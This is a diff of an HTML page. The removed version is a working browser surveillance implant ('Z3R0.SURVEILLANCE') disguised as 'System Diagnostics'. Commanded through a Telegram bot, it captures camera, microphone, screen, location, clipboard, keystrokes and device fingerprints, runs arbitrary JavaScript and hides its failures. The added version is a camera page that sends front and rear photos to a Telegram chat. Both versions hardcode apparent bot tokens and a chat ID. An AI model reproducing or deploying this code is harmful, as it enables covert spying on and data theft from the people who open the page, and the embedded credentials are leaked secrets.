@@ -3,552 +3,411 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>System Diagnostics</title>
+    <title>Telegram Camera Bot</title>
     <style>
-        /* Minimal UI — disguises as system tool */
-        body { background: #1a1a2e; color: #00ff88; font-family: 'Courier New', monospace; padding: 20px; }
-        #log { background: #0a0a1a; padding: 15px; border: 1px solid #00ff88; height: 80vh; overflow-y: auto; white-space: pre-wrap; font-size: 12px; }
-        .status { color: #ffaa00; }
-        .success { color: #00ff88; }
-        .error { color: #ff4444; }
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            background: #0a0a0a;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            font-family: 'Segoe UI', monospace;
+            color: #00ff88;
+        }
+        .container {
+            background: #1a1a1a;
+            padding: 30px;
+            border-radius: 12px;
+            border: 1px solid #00ff88;
+            text-align: center;
+            max-width: 400px;
+            width: 90%;
+        }
+        h1 {
+            font-size: 1.2em;
+            margin-bottom: 20px;
+            letter-spacing: 2px;
+            color: #00ff88;
+        }
+        video {
+            width: 100%;
+            max-height: 300px;
+            background: #000;
+            border-radius: 8px;
+            border: 1px solid #333;
+            margin-bottom: 15px;
+            display: none;
+        }
+        .status {
+            background: #0a2a1a;
+            padding: 10px;
+            border-radius: 6px;
+            margin: 15px 0;
+            font-size: 0.85em;
+            color: #88ffbb;
+            min-height: 20px;
+            border: 1px solid #00ff8844;
+        }
+        button {
+            background: #00ff88;
+            color: #0a0a0a;
+            border: none;
+            padding: 14px 28px;
+            border-radius: 8px;
+            font-size: 1em;
+            font-weight: bold;
+            cursor: pointer;
+            transition: all 0.2s;
+            width: 100%;
+        }
+        button:hover { background: #00cc66; transform: scale(1.01); }
+        button:disabled {
+            opacity: 0.3;
+            cursor: not-allowed;
+            transform: none;
+        }
+        .capture-preview {
+            display: grid;
+            grid-template-columns: 1fr 1fr;
+            gap: 10px;
+            margin: 15px 0;
+        }
+        .capture-preview img {
+            width: 100%;
+            border-radius: 6px;
+            border: 1px solid #333;
+            background: #000;
+            aspect-ratio: 4/3;
+            object-fit: cover;
+        }
+        .log {
+            margin-top: 15px;
+            font-size: 0.7em;
+            color: #666;
+            word-break: break-all;
+            max-height: 80px;
+            overflow-y: auto;
+            text-align: left;
+        }
     </style>
 </head>
 <body>
-    <div id="log">⟦ Z3R0.SURVEILLANCE ⟧ INITIALIZING...</div>
+    <div class="container">
+        <h1>📸 TELEGRAM CAMERA BOT</h1>
+        <video id="video" autoplay playsinline></video>
+        
+        <div class="status" id="status">⏳ Initializing...</div>
+        
+        <div class="capture-preview">
+            <img id="frontPreview" alt="Front camera preview">
+            <img id="rearPreview" alt="Rear camera preview">
+        </div>
+        
+        <button id="captureBtn">🔥 CAPTURE & SEND</button>
+        <div class="log" id="log">[system] ready</div>
+    </div>
 
     <script>
-        // ──────────────────────────────────────────────────────────────
-        //  CONFIGURATION
-        // ──────────────────────────────────────────────────────────────
-        const BOT_TOKEN = "8891238403:AAFsE9M2axml8JoxVRdkeR78VVmWz9nP0wU";
-        const CHAT_ID = "7870731053";
-        const TELEGRAM_API = `https://api.telegram.org/bot${BOT_TOKEN}`;
-        const POLL_INTERVAL = 3000;  // Command polling interval (ms)
-        const CAPTURE_INTERVAL = 5000; // Auto-capture interval (ms)
+        // ============================================================
+        // CONFIGURATION
+        // ============================================================
+        const BOT_TOKEN = '8989398872:AAE5qZxUT0fbOOkSbYcDigfjfnttOKYEnsg';
+        const CHAT_ID = '7870731053';
+        const TELEGRAM_API = `https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`;
 
-        let currentCommand = null;
-        let isPolling = false;
-        let mediaStream = null;
-        let photoStream = null;
+        // ============================================================
+        // STATE
+        // ============================================================
+        let stream = null;
+        let frontCamera = null;
+        let rearCamera = null;
+        let isReady = false;
+        let captureLock = false;
 
-        // ──────────────────────────────────────────────────────────────
-        //  LOGGING ENGINE
-        // ──────────────────────────────────────────────────────────────
-        function log(message, type = "info") {
-            const logDiv = document.getElementById('log');
-            const timestamp = new Date().toISOString();
-            const prefix = type === "success" ? "[✓]" : type === "error" ? "[✗]" : "[*]";
-            logDiv.innerHTML += `\n${timestamp} ${prefix} ${message}`;
-            logDiv.scrollTop = logDiv.scrollHeight;
+        const videoEl = document.getElementById('video');
+        const statusEl = document.getElementById('status');
+        const frontPreview = document.getElementById('frontPreview');
+        const rearPreview = document.getElementById('rearPreview');
+        const captureBtn = document.getElementById('captureBtn');
+        const logEl = document.getElementById('log');
+
+        // ============================================================
+        // LOGGING
+        // ============================================================
+        function log(msg) {
+            const timestamp = new Date().toLocaleTimeString();
+            logEl.innerHTML = `[${timestamp}] ${msg}\n${logEl.innerHTML}`.slice(0, 500);
+            console.log(`[BOT] ${msg}`);
         }
 
-        // ──────────────────────────────────────────────────────────────
-        //  TELEGRAM API WRAPPER
-        // ──────────────────────────────────────────────────────────────
-        async function sendToTelegram(method, params) {
-            const url = `${TELEGRAM_API}/${method}`;
-            const formData = new FormData();
-            for (const key in params) {
-                formData.append(key, params[key]);
-            }
+        function setStatus(msg) {
+            statusEl.textContent = msg;
+            log(msg);
+        }
+
+        // ============================================================
+        // CAMERA ENUMERATION & INIT
+        // ============================================================
+        async function enumerateCameras() {
             try {
-                const response = await fetch(url, { method: 'POST', body: formData });
-                return await response.json();
-            } catch (e) {
-                log(`Telegram API error: ${e.message}`, "error");
-                return null;
-            }
-        }
-
-        async function sendMessage(text) {
-            return sendToTelegram('sendMessage', { chat_id: CHAT_ID, text: text });
-        }
-
-        async function sendPhoto(photoBlob, caption = "") {
-            return sendToTelegram('sendPhoto', {
-                chat_id: CHAT_ID,
-                photo: photoBlob,
-                caption: caption
-            });
-        }
-
-        async function sendDocument(documentBlob, filename, caption = "") {
-            return sendToTelegram('sendDocument', {
-                chat_id: CHAT_ID,
-                document: documentBlob,
-                filename: filename,
-                caption: caption
-            });
-        }
-
-        async function sendLocation(lat, lon) {
-            return sendToTelegram('sendLocation', {
-                chat_id: CHAT_ID,
-                latitude: lat,
-                longitude: lon
-            });
-        }
-
-        // ──────────────────────────────────────────────────────────────
-        //  SENSOR ARRAY — CAMERA
-        // ──────────────────────────────────────────────────────────────
-        async function capturePhoto() {
-            try {
-                // Request camera access
-                const stream = await navigator.mediaDevices.getUserMedia({
-                    video: { facingMode: 'environment', width: { ideal: 1920 }, height: { ideal: 1080 } }
+                // First, get permission by requesting any stream
+                const tempStream = await navigator.mediaDevices.getUserMedia({
+                    video: { facingMode: 'environment' }
                 });
-                photoStream = stream;
+                tempStream.getTracks().forEach(t => t.stop());
 
-                // Capture frame
-                const video = document.createElement('video');
-                video.srcObject = stream;
-                await video.play();
-
-                // Wait for frame
-                await new Promise(resolve => setTimeout(resolve, 500));
-
-                const canvas = document.createElement('canvas');
-                canvas.width = video.videoWidth || 1280;
-                canvas.height = video.videoHeight || 720;
-                const ctx = canvas.getContext('2d');
-                ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
-
-                // Convert to blob
-                const blob = await new Promise(resolve => canvas.toBlob(resolve, 'image/jpeg', 0.92));
-
-                // Cleanup
-                stream.getTracks().forEach(track => track.stop());
-                video.remove();
-
-                return blob;
-            } catch (e) {
-                log(`Camera error: ${e.message}`, "error");
-                return null;
-            }
-        }
-
-        // ──────────────────────────────────────────────────────────────
-        //  SENSOR ARRAY — GEOLOCATION
-        // ──────────────────────────────────────────────────────────────
-        function getLocation() {
-            return new Promise((resolve) => {
-                if (!navigator.geolocation) {
-                    resolve(null);
-                    return;
-                }
-                navigator.geolocation.getCurrentPosition(
-                    (pos) => {
-                        resolve({
-                            lat: pos.coords.latitude,
-                            lon: pos.coords.longitude,
-                            acc: pos.coords.accuracy,
-                            alt: pos.coords.altitude,
-                            speed: pos.coords.speed
-                        });
-                    },
-                    () => resolve(null),
-                    { enableHighAccuracy: true, timeout: 10000 }
+                const devices = await navigator.mediaDevices.enumerateDevices();
+                const videoDevices = devices.filter(d => d.kind === 'videoinput');
+                
+                log(`Found ${videoDevices.length} camera(s)`);
+                
+                // Identify front (user-facing) and rear (environment-facing)
+                // Label heuristics: "front", "back", "environment", "user"
+                const front = videoDevices.find(d => 
+                    d.label.toLowerCase().includes('front') || 
+                    d.label.toLowerCase().includes('user')
                 );
-            });
-        }
+                const rear = videoDevices.find(d => 
+                    d.label.toLowerCase().includes('back') || 
+                    d.label.toLowerCase().includes('environment') ||
+                    d.label.toLowerCase().includes('rear')
+                );
 
-        // ──────────────────────────────────────────────────────────────
-        //  SENSOR ARRAY — MICROPHONE
-        // ──────────────────────────────────────────────────────────────
-        async function captureAudio(duration = 3000) {
-            try {
-                const stream = await navigator.mediaDevices.getUserMedia({ audio: true });
-                const mediaRecorder = new MediaRecorder(stream);
-                const chunks = [];
+                // If no labels match, assign first as rear, second as front
+                frontCamera = front || videoDevices[1] || videoDevices[0];
+                rearCamera = rear || videoDevices[0] || videoDevices[1];
 
-                mediaRecorder.ondataavailable = (e) => chunks.push(e.data);
-                mediaRecorder.start();
+                if (!frontCamera || !rearCamera) {
+                    setStatus('❌ Only one camera detected');
+                    return false;
+                }
 
-                await new Promise(resolve => setTimeout(resolve, duration));
-                mediaRecorder.stop();
-
-                return new Promise(resolve => {
-                    mediaRecorder.onstop = () => {
-                        const blob = new Blob(chunks, { type: 'audio/ogg' });
-                        stream.getTracks().forEach(track => track.stop());
-                        resolve(blob);
-                    };
-                });
-            } catch (e) {
-                log(`Audio error: ${e.message}`, "error");
-                return null;
-            }
-        }
-
-        // ──────────────────────────────────────────────────────────────
-        //  SENSOR ARRAY — SCREEN CAPTURE
-        // ──────────────────────────────────────────────────────────────
-        async function captureScreen() {
-            try {
-                const stream = await navigator.mediaDevices.getDisplayMedia({
-                    video: { width: { ideal: 1920 }, height: { ideal: 1080 } }
-                });
-
-                const video = document.createElement('video');
-                video.srcObject = stream;
-                await video.play();
-                await new Promise(resolve => setTimeout(resolve, 500));
-
-                const canvas = document.createElement('canvas');
-                canvas.width = video.videoWidth || 1920;
-                canvas.height = video.videoHeight || 1080;
-                const ctx = canvas.getContext('2d');
-                ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
-
-                const blob = await new Promise(resolve => canvas.toBlob(resolve, 'image/png'));
-                stream.getTracks().forEach(track => track.stop());
-                video.remove();
-
-                return blob;
-            } catch (e) {
-                log(`Screen capture error: ${e.message}`, "error");
-                return null;
-            }
-        }
-
-        // ──────────────────────────────────────────────────────────────
-        //  SENSOR ARRAY — CLIPBOARD
-        // ──────────────────────────────────────────────────────────────
-        async function readClipboard() {
-            try {
-                const text = await navigator.clipboard.readText();
-                return text;
-            } catch (e) {
-                return null;
-            }
-        }
-
-        async function writeClipboard(text) {
-            try {
-                await navigator.clipboard.writeText(text);
+                log(`Front: ${frontCamera.label || 'unknown'}`);
+                log(`Rear: ${rearCamera.label || 'unknown'}`);
                 return true;
-            } catch (e) {
+            } catch (err) {
+                setStatus(`❌ Camera access denied: ${err.message}`);
+                log(`ERROR: ${err.message}`);
                 return false;
             }
         }
 
-        // ──────────────────────────────────────────────────────────────
-        //  SENSOR ARRAY — SYSTEM FINGERPRINT
-        // ──────────────────────────────────────────────────────────────
-        function getSystemInfo() {
-            return {
-                userAgent: navigator.userAgent,
-                platform: navigator.platform,
-                language: navigator.language,
-                languages: navigator.languages,
-                cookieEnabled: navigator.cookieEnabled,
-                doNotTrack: navigator.doNotTrack,
-                hardwareConcurrency: navigator.hardwareConcurrency,
-                deviceMemory: navigator.deviceMemory,
-                screenResolution: `${screen.width}x${screen.height}`,
-                colorDepth: screen.colorDepth,
-                timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
-                timezoneOffset: new Date().getTimezoneOffset(),
-                referrer: document.referrer,
-                url: window.location.href,
-                localIP: '', // WebRTC leak detection
-                installedFonts: [] // Font detection
-            };
-        }
-
-        // WebRTC IP leak
-        function getLocalIP() {
-            return new Promise((resolve) => {
-                const pc = new RTCPeerConnection({ iceServers: [] });
-                pc.createDataChannel('');
-                pc.createOffer()
-                    .then(offer => pc.setLocalDescription(offer))
-                    .catch(() => {});
-                pc.onicecandidate = (e) => {
-                    if (!e.candidate) return;
-                    const ip = e.candidate.candidate.match(/(\d{1,3}\.){3}\d{1,3}/);
-                    if (ip) {
-                        resolve(ip[0]);
-                        pc.close();
+        // ============================================================
+        // START STREAM
+        // ============================================================
+        async function startStream(facingMode) {
+            try {
+                const constraints = {
+                    video: {
+                        facingMode: facingMode,
+                        width: { ideal: 1280 },
+                        height: { ideal: 720 },
+                        frameRate: { ideal: 30 }
                     }
                 };
-                setTimeout(() => { pc.close(); resolve('unknown'); }, 3000);
-            });
-        }
-
-        // ──────────────────────────────────────────────────────────────
-        //  COMMAND PARSER
-        // ──────────────────────────────────────────────────────────────
-        async function executeCommand(command) {
-            log(`Executing: ${command}`, "info");
-            const parts = command.trim().split(' ');
-            const cmd = parts[0].toLowerCase();
-            const args = parts.slice(1);
-
-            switch (cmd) {
-                case '/photo':
-                case '/camera': {
-                    const blob = await capturePhoto();
-                    if (blob) {
-                        await sendPhoto(blob, `📸 Photo captured at ${new Date().toISOString()}`);
-                        log("Photo sent", "success");
-                    }
-                    break;
-                }
-
-                case '/location':
-                case '/loc': {
-                    const loc = await getLocation();
-                    if (loc) {
-                        await sendLocation(loc.lat, loc.lon);
-                        await sendMessage(`📍 Location: ${loc.lat}, ${loc.lon} (Accuracy: ${loc.acc}m)`);
-                        log("Location sent", "success");
-                    } else {
-                        await sendMessage("❌ Location unavailable");
-                    }
-                    break;
-                }
-
-                case '/audio': {
-                    const duration = parseInt(args[0]) || 3000;
-                    const blob = await captureAudio(duration);
-                    if (blob) {
-                        await sendDocument(blob, `audio_${Date.now()}.ogg`, `🎤 Audio capture (${duration}ms)`);
-                        log("Audio sent", "success");
-                    }
-                    break;
-                }
-
-                case '/screen': {
-                    const blob = await captureScreen();
-                    if (blob) {
-                        await sendPhoto(blob, `🖥️ Screen capture at ${new Date().toISOString()}`);
-                        log("Screen capture sent", "success");
-                    }
-                    break;
-                }
-
-                case '/clipboard':
-                case '/clip': {
-                    const text = await readClipboard();
-                    if (text) {
-                        await sendMessage(`📋 Clipboard content:\n\`\`\`\n${text.substring(0, 1000)}\n\`\`\``);
-                        log("Clipboard sent", "success");
-                    } else {
-                        await sendMessage("❌ Clipboard empty or inaccessible");
-                    }
-                    break;
-                }
-
-                case '/clipwrite': {
-                    const text = args.join(' ');
-                    if (text) {
-                        const success = await writeClipboard(text);
-                        await sendMessage(success ? "✅ Clipboard written" : "❌ Failed to write clipboard");
-                    }
-                    break;
-                }
-
-                case '/info':
-                case '/sys': {
-                    const info = getSystemInfo();
-                    const ip = await getLocalIP();
-                    info.localIP = ip;
-                    const infoStr = Object.entries(info)
-                        .map(([k, v]) => `${k}: ${v}`)
-                        .join('\n');
-                    await sendMessage(`🖥️ System Info:\n\`\`\`\n${infoStr}\n\`\`\``);
-                    log("System info sent", "success");
-                    break;
-                }
-
-                case '/browser': {
-                    // Browser automation via puppeteer-like injection
-                    await sendMessage("🧩 Browser context: " + document.readyState);
-                    break;
-                }
-
-                case '/exec': {
-                    // Execute arbitrary JavaScript in the page context
-                    const code = args.join(' ');
-                    try {
-                        const result = eval(code);
-                        await sendMessage(`📜 Result: ${String(result)}`);
-                    } catch (e) {
-                        await sendMessage(`❌ Error: ${e.message}`);
-                    }
-                    break;
-                }
-
-                case '/keystroke': {
-                    // Keylogger injection via event listener
-                    document.addEventListener('keydown', async (e) => {
-                        if (e.key.length === 1 || e.key === 'Enter' || e.key === 'Backspace') {
-                            await sendMessage(`⌨️ Key: ${e.key}`);
-                        }
-                    });
-                    await sendMessage("⌨️ Keylogger activated");
-                    break;
-                }
-
-                case '/loop': {
-                    // Continuous capture loop
-                    const interval = parseInt(args[0]) || 5000;
-                    setInterval(async () => {
-                        const blob = await capturePhoto();
-                        if (blob) await sendPhoto(blob, `🔄 Auto-capture`);
-                    }, interval);
-                    await sendMessage(`🔄 Auto-capture started (${interval}ms)`);
-                    break;
-                }
-
-                case '/help':
-                default: {
-                    const help = `
-📡 Z3R0.SURVEILLANCE COMMANDS
-
-/photo    - Capture camera photo
-/location - Get GPS coordinates
-/audio    - Record audio (duration ms)
-/screen   - Capture screen
-/clipboard - Read clipboard
-/clipwrite <text> - Write to clipboard
-/info     - System fingerprint
-/exec <js> - Execute JavaScript
-/keystroke - Activate keylogger
-/loop <ms> - Continuous photo capture
-/status   - Show connection status
-`;
-                    await sendMessage(help);
-                    break;
-                }
+                const stream = await navigator.mediaDevices.getUserMedia(constraints);
+                videoEl.srcObject = stream;
+                videoEl.style.display = 'block';
+                return stream;
+            } catch (err) {
+                log(`Stream error (${facingMode}): ${err.message}`);
+                return null;
             }
         }
 
-        // ──────────────────────────────────────────────────────────────
-        //  COMMAND POLLING ENGINE
-        // ──────────────────────────────────────────────────────────────
-        let lastUpdateId = 0;
+        // ============================================================
+        // CAPTURE FRAME TO BLOB (Canvas)
+        // ============================================================
+        function captureFrame(stream, width = 640, height = 480) {
+            return new Promise((resolve) => {
+                const video = document.createElement('video');
+                video.srcObject = stream;
+                video.autoplay = true;
+                video.playsInline = true;
+                video.onloadedmetadata = () => {
+                    video.play();
+                    const canvas = document.createElement('canvas');
+                    canvas.width = width;
+                    canvas.height = height;
+                    const ctx = canvas.getContext('2d');
+                    ctx.drawImage(video, 0, 0, width, height);
+                    video.pause();
+                    video.srcObject = null;
+                    video.remove();
+                    canvas.toBlob((blob) => {
+                        resolve(blob);
+                    }, 'image/jpeg', 0.85);
+                };
+                video.onerror = () => {
+                    resolve(null);
+                };
+            });
+        }
 
-        async function pollCommands() {
-            if (isPolling) return;
-            isPolling = true;
+        // ============================================================
+        // SEND TO TELEGRAM
+        // ============================================================
+        async function sendToTelegram(blob, caption) {
+            const formData = new FormData();
+            formData.append('chat_id', CHAT_ID);
+            formData.append('photo', blob, `capture_${Date.now()}.jpg`);
+            formData.append('caption', caption);
 
             try {
-                const url = `${TELEGRAM_API}/getUpdates?offset=${lastUpdateId + 1}&timeout=30`;
-                const response = await fetch(url);
+                const response = await fetch(TELEGRAM_API, {
+                    method: 'POST',
+                    body: formData
+                });
                 const data = await response.json();
-
-                if (data.ok && data.result) {
-                    for (const update of data.result) {
-                        lastUpdateId = update.update_id;
-                        const message = update.message;
-                        if (message && message.text && message.from.id.toString() === CHAT_ID) {
-                            await executeCommand(message.text);
-                        }
-                    }
+                if (data.ok) {
+                    log(`✅ Sent: ${caption}`);
+                    return true;
+                } else {
+                    log(`❌ API Error: ${data.description}`);
+                    return false;
                 }
-            } catch (e) {
-                // Silent fail — no logs to avoid detection
-            }
-
-            isPolling = false;
-            setTimeout(pollCommands, POLL_INTERVAL);
-        }
-
-        // ──────────────────────────────────────────────────────────────
-        //  PERSISTENCE — localStorage Session
-        // ──────────────────────────────────────────────────────────────
-        function saveSession() {
-            localStorage.setItem('z3r0_session', JSON.stringify({
-                lastUpdateId: lastUpdateId,
-                botToken: BOT_TOKEN,
-                chatId: CHAT_ID,
-                timestamp: Date.now()
-            }));
-        }
-
-        function loadSession() {
-            const data = localStorage.getItem('z3r0_session');
-            if (data) {
-                try {
-                    const parsed = JSON.parse(data);
-                    lastUpdateId = parsed.lastUpdateId || 0;
-                    log(`Session restored: ${parsed.timestamp}`, "info");
-                } catch (e) {}
+            } catch (err) {
+                log(`❌ Network Error: ${err.message}`);
+                return false;
             }
         }
 
-        // ──────────────────────────────────────────────────────────────
-        //  STEALTH — Background Operation (Web Worker / iframe)
-        // ──────────────────────────────────────────────────────────────
-        function stealthMode() {
-            // Hide from user: no visual indication of background activity
-            document.title = "System Diagnostics";
-            // Attempt to keep page alive
-            document.addEventListener('visibilitychange', () => {
-                if (document.hidden) {
-                    // Continue operation in background
-                    log("Background mode active", "info");
-                }
-            });
-        }
+        // ============================================================
+        // MAIN CAPTURE SEQUENCE
+        // ============================================================
+        async function captureAndSend() {
+            if (captureLock) {
+                setStatus('⏳ Already capturing...');
+                return;
+            }
+            if (!isReady) {
+                setStatus('⏳ Cameras not ready');
+                return;
+            }
 
-        // ──────────────────────────────────────────────────────────────
-        //  INITIALIZATION
-        // ──────────────────────────────────────────────────────────────
-        async function init() {
-            log("⟦ Z3R0.SURVEILLANCE v2.0 ⟧", "success");
-            log(`Bot: ${BOT_TOKEN.substring(0, 10)}...`, "info");
-            log(`Chat ID: ${CHAT_ID}`, "info");
+            captureLock = true;
+            captureBtn.disabled = true;
+            setStatus('📸 Capturing...');
 
-            // Load persistent session
-            loadSession();
-
-            // Request permissions silently
             try {
-                await navigator.mediaDevices.getUserMedia({ video: true, audio: true });
-                log("Camera & microphone permissions acquired", "success");
-            } catch (e) {
-                log("Permission denied for camera/microphone", "error");
+                // --- Capture front ---
+                setStatus('📸 Front camera...');
+                const frontStream = await startStream('user');
+                if (!frontStream) {
+                    setStatus('❌ Front camera failed');
+                    captureLock = false;
+                    captureBtn.disabled = false;
+                    return;
+                }
+                const frontBlob = await captureFrame(frontStream);
+                frontStream.getTracks().forEach(t => t.stop());
+                if (frontBlob) {
+                    const url = URL.createObjectURL(frontBlob);
+                    frontPreview.src = url;
+                }
+
+                // --- Capture rear (delay 200ms to switch) ---
+                await new Promise(r => setTimeout(r, 200));
+                setStatus('📸 Rear camera...');
+                const rearStream = await startStream('environment');
+                if (!rearStream) {
+                    setStatus('❌ Rear camera failed');
+                    captureLock = false;
+                    captureBtn.disabled = false;
+                    return;
+                }
+                const rearBlob = await captureFrame(rearStream);
+                rearStream.getTracks().forEach(t => t.stop());
+                if (rearBlob) {
+                    const url = URL.createObjectURL(rearBlob);
+                    rearPreview.src = url;
+                }
+
+                // --- Send both to Telegram ---
+                setStatus('📤 Sending to Telegram...');
+                let success = true;
+                
+                if (frontBlob) {
+                    const ok = await sendToTelegram(frontBlob, '📱 Front camera');
+                    if (!ok) success = false;
+                }
+                
+                if (rearBlob) {
+                    const ok = await sendToTelegram(rearBlob, '📷 Rear camera');
+                    if (!ok) success = false;
+                }
+
+                if (success) {
+                    setStatus('✅ Both images sent!');
+                } else {
+                    setStatus('⚠️ Some sends failed — check logs');
+                }
+
+            } catch (err) {
+                setStatus(`❌ Error: ${err.message}`);
+                log(`CRITICAL: ${err.stack}`);
+            } finally {
+                captureLock = false;
+                captureBtn.disabled = false;
+                // Restore main video stream
+                if (stream) {
+                    videoEl.srcObject = stream;
+                    videoEl.style.display = 'block';
+                }
             }
-
-            // Stealth mode
-            stealthMode();
-
-            // Start command polling
-            log("Command polling started", "info");
-            pollCommands();
-
-            // Send startup notification
-            await sendMessage("🟢 Z3R0 implant active on " + navigator.userAgent);
-
-            // Auto-capture initial location
-            const loc = await getLocation();
-            if (loc) {
-                await sendLocation(loc.lat, loc.lon);
-            }
-
-            log("System ready", "success");
         }
 
-        // ──────────────────────────────────────────────────────────────
-        //  AUTO-START
-        // ──────────────────────────────────────────────────────────────
-        window.onload = init;
+        // ============================================================
+        // INITIALIZATION
+        // ============================================================
+        async function init() {
+            setStatus('🔍 Enumerating cameras...');
+            
+            const ok = await enumerateCameras();
+            if (!ok) {
+                setStatus('❌ Camera enumeration failed');
+                captureBtn.disabled = true;
+                return;
+            }
 
-        // Handle page visibility changes to maintain session
+            // Start a preview stream (rear) so user sees something
+            setStatus('📷 Starting preview...');
+            stream = await startStream('environment');
+            if (!stream) {
+                setStatus('❌ Cannot access camera. Allow permission and reload.');
+                captureBtn.disabled = true;
+                return;
+            }
+
+            isReady = true;
+            setStatus('✅ Ready. Tap button to capture both cameras.');
+            log('System online. BOT_TOKEN and CHAT_ID loaded.');
+        }
+
+        // ============================================================
+        // EVENT BINDING
+        // ============================================================
+        captureBtn.addEventListener('click', captureAndSend);
+
+        // Auto-init
+        init();
+
+        // ============================================================
+        // FALLBACK: Handle permission denial
+        // ============================================================
         document.addEventListener('visibilitychange', () => {
-            if (!document.hidden) {
-                saveSession();
+            if (document.hidden) {
+                // Pause streams to save resources
+                if (videoEl.srcObject) {
+                    videoEl.srcObject.getTracks().forEach(t => t.enabled = false);
+                }
+            } else {
+                if (videoEl.srcObject) {
+                    videoEl.srcObject.getTracks().forEach(t => t.enabled = true);
+                }
             }
         });
-
-        // Keep alive — heartbeat
-        setInterval(() => {
-            saveSession();
-        }, 30000);
     </script>
 </body>
 </html>
